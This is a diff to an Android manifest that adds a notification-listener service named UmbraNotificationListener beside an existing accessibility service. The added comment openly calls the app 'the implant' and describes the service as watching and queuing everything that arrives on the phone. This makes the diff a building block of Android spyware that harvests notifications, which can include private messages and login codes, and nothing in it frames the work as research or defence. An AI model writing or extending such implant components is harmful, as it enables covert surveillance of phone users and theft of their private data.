@@ -222,5 +222,17 @@
                 android:name="android.accessibilityservice"
                 android:resource="@xml/accessibility_service_config" />
         </service>
+        <!-- The listener of the notifications: the watcher of what
+             arrives on the phone.  The system binds it while the user
+             has it enabled, and the implant queues what it posts. -->
+        <service
+            android:name=".UmbraNotificationListener"
+            android:enabled="true"
+            android:exported="false"
+            android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
+            <intent-filter>
+                <action android:name="android.service.notification.NotificationListenerService" />
+            </intent-filter>
+        </service>
     </application>
 </manifest>
